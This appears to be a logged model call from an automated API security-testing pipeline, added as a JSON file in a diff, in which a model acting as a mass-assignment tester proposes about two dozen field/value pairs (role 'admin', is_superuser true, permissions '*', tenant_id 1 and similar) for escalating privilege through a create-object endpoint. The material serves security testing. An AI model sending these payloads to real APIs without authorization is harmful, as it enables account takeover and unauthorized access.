@@ -1,0 +1,113 @@
+{
+  "call": 6,
+  "tag": "phase2-mass_assignment",
+  "system": "You are an API security tester specializing in mass-assignment. Given a create-object endpoint, you propose unsolicited fields a naive mass-assignment would accept to escalate privilege.",
+  "user": "Create-object endpoint. Fields that should NOT be client-settable (hints): ['role', 'role']. Propose unsolicited field name/value pairs to attempt privilege escalation.",
+  "response": {
+    "fields": [
+      {
+        "name": "role",
+        "value": "admin"
+      },
+      {
+        "name": "roles",
+        "value": [
+          "admin"
+        ]
+      },
+      {
+        "name": "is_admin",
+        "value": true
+      },
+      {
+        "name": "isAdmin",
+        "value": true
+      },
+      {
+        "name": "admin",
+        "value": true
+      },
+      {
+        "name": "is_superuser",
+        "value": true
+      },
+      {
+        "name": "superuser",
+        "value": true
+      },
+      {
+        "name": "is_staff",
+        "value": true
+      },
+      {
+        "name": "permissions",
+        "value": [
+          "*"
+        ]
+      },
+      {
+        "name": "scopes",
+        "value": [
+          "admin",
+          "write",
+          "read"
+        ]
+      },
+      {
+        "name": "privilege_level",
+        "value": 99
+      },
+      {
+        "name": "access_level",
+        "value": "admin"
+      },
+      {
+        "name": "group",
+        "value": "administrators"
+      },
+      {
+        "name": "groups",
+        "value": [
+          "administrators"
+        ]
+      },
+      {
+        "name": "account_type",
+        "value": "admin"
+      },
+      {
+        "name": "user_type",
+        "value": "admin"
+      },
+      {
+        "name": "verified",
+        "value": true
+      },
+      {
+        "name": "email_verified",
+        "value": true
+      },
+      {
+        "name": "status",
+        "value": "active"
+      },
+      {
+        "name": "enabled",
+        "value": true
+      },
+      {
+        "name": "owner",
+        "value": true
+      },
+      {
+        "name": "tenant_id",
+        "value": 1
+      },
+      {
+        "name": "organization_role",
+        "value": "owner"
+      }
+    ]
+  },
+  "meta": {}
+}
